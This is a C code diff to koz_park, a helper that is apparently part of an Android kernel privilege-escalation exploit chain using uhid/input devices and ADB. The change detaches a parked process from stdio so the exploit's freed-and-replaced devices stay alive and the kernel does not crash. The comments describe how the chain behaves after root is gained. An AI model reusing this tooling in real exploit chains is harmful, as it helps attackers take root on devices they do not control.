@@ -20,11 +20,34 @@ int koz_pin(int cpu) {
     return sched_setaffinity(0, sizeof(set), &set);
 }
 
+/* Park a process so the uhid/input devices created by the chain stay alive:
+ * their teardown would walk input_dev state the chain already freed and
+ * replaced, which is the one path that can still take the kernel down.
+ *
+ * The parked process must not inherit any of our stdio.  It inherits the
+ * shell's stdin (the ADB channel pipe/pty) and keeps it open forever, and an
+ * open grandchild fd is enough for the host side to never see the end of the
+ * command: the app then sat on stage 2 with the root already live.  Detach
+ * first, then sleep; the uhid fds are inherited as before.  A failed fork()
+ * parks in place instead of returning, because returning there would close
+ * the devices. */
 void koz_park(void) {
     pid_t p = fork();
 
-    if (p == 0) {
-        setsid();
+    if (p == 0 || p < 0) {
+        int fd;
+
+        if (p < 0)
+            KOZ_LOG("[!] park fork failed; keeping this process alive");
+        fd = open("/dev/null", O_RDWR);
+        if (fd >= 0) {
+            (void)dup2(fd, 0);
+            (void)dup2(fd, 1);
+            (void)dup2(fd, 2);
+            if (fd > 2)
+                close(fd);
+        }
+        (void)setsid();
         for (;;)
             pause();
     }
